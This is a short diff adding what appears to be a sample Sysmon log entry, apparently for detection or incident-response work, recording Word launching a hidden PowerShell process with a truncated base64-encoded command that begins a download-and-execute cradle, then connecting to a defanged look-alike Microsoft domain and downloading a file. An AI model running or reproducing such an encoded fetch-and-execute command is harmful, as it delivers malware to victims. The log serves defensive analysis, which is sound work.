@@ -1,0 +1,6 @@
+Sysmon EventID 1 - Process Create
+Image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+CommandLine: powershell -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQA...
+ParentImage: C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE
+Network connection to hxxp://update-microsoft-cdn[.]com (10.10.10.25 -> 45.33.32.156)
+Downloaded file hash: 275a021bbfb6489e54d471899f7db9d1663fc695ec2fe2a2c4538aabf651fd0f
